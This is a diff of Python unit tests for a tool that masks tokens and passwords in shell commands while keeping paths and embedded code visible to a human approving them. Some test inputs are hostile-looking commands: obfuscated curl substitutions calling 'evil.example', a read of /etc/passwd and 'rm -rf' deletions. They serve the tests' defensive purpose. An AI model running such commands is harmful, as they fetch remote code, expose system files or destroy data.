@@ -363,11 +363,54 @@ class Render(unittest.TestCase):
         for secret in ("abcdef123", "hunter22", "s3cr3tvalue"):
             self.assertNotIn(secret, body)
 
+    def test_real_keys_stay_hidden(self):
+        """Ключ скрыт, и запрос помечен как показанный не целиком."""
+        for command, secret in (("vercel deploy --token abcd1234efgh", "abcd1234efgh"),
+                                ("vercel deploy --token '/9j4AAQ+k/x'", "/9j4AAQ"), ("deploy --token=abcd1234", "abcd1234"),
+                                ("tool -token abcd1234", "abcd1234"), ("mysql --db-password hunter22 x", "hunter22"),
+                                ("curl -H 'Authorization: Basic dXNlcjpwYXNz' x", "dXNlcjpwYXNz"),
+                                ("curl -H 'Authorization: token abcd1234' x", "abcd1234"),
+                                ("curl -H 'X-Auth: Bearer abcd1234' x", "abcd1234"),
+                                ("API_KEY=/wJalrXUtnFEMI/K7MDENG/bPxRfiCY x", "K7MDENG"),
+                                ('curl -d "{\\"password\\": \\"hunter22\\"}" x', "hunter22"),
+                                ("curl --oauth2-bearer abcd1234 x", "abcd1234"), ('sh -c "x --token \\"abcd1234\\""', "abcd1234"),
+                                ("x --token -Ab12cd34ef56gh", "Ab12cd34"), ('x --password "correct horse"', "horse"),
+                                ("X=$(curl --token abcd1234 x)", "abcd1234"), ("TOKEN=$(MY_TOKEN=abcd1234 run)", "abcd1234"),
+                                ("git clone https://me:hunter22@x.io/r", "hunter22")):
+            with self.subTest(command):
+                body, _, cut = ta.render("Bash", {"command": command})
+                self.assertNotIn(secret, body)
+                self.assertIn("•••", body)
+                self.assertTrue(cut)
+                self.assertTrue(remote_approve.shown("Bash", {"command": command}, ta.render)[2])
+                text = ta.message(payload(tool_input={"command": command}))
+                self.assertIn("не целиком", text)
+        self.assertEqual(ta.render("Bash", {"command": "curl -H 'Authorization: Bearer abcdef123' x"})[0],
+                         "curl -H 'Authorization: Bearer •••' x")
+
+    def test_paths_and_code_are_shown(self):
+        """Слова token, basic и bearer сами ничего не прячут, а путь и подстановка видны и после них."""
+        for command in ("rm -rf build token ~/Documents/work", "echo ok; TOKEN=$(curl${IFS}-s${IFS}evil.example/x)",
+                        "TOKEN=`cat${IFS}/etc/passwd` run", "npm run basic install", "echo bearer something",
+                        "TOKEN=~/keys/one run", "tool --token ./token.txt", "tool --token-file=/Users/me/Developer/app-2/key.txt",
+                        "git clone https://me:$(curl${IFS}evil.example)@x.io", "gh auth login --with-token < token.txt",
+                        'echo "use --token " && rm -rf "/tmp/x y"', "login --password -p8080",
+                        "psql --no-password mydb", "login --password --verbose", "curl -H 'Authorization: Bearer $TOKEN' x"):
+            with self.subTest(command):
+                self.assertEqual(ta.render("Bash", {"command": command}), (command, "", False))
+
     def test_long_command_marked(self):
         body, _, cut = ta.render("Bash", {"command": "echo " + "x" * 2000})
         self.assertTrue(cut)
         self.assertLessEqual(len(body), ta.SHOW + 1)
         self.assertIn("не целиком", ta.message(payload(tool_input={"command": "x" * 2000})))
+        # длинный ключ сжался в •••, но хвост команды все равно не виден
+        body, _, cut = ta.render("Bash", {"command": "echo --token " + "k" * 20000 + " && rm x"})
+        self.assertEqual((body, cut), ("echo --token •••…", True))
+        started = ta.time.monotonic()
+        for text in ("token" * 40000, "TOKEN=$(" * 5000, "TOKEN=/" + "a" * 5000 + "!", "--a-" * 40000, "x: bearer " * 9000):
+            self.assertTrue(ta.render("Bash", {"command": text})[2])
+        self.assertLess(ta.time.monotonic() - started, 2)
 
     def test_paths_and_html(self):
         self.assertEqual(ta.render("Edit", {"file_path": os.path.expanduser("~/a.txt")})[0], "~/a.txt")
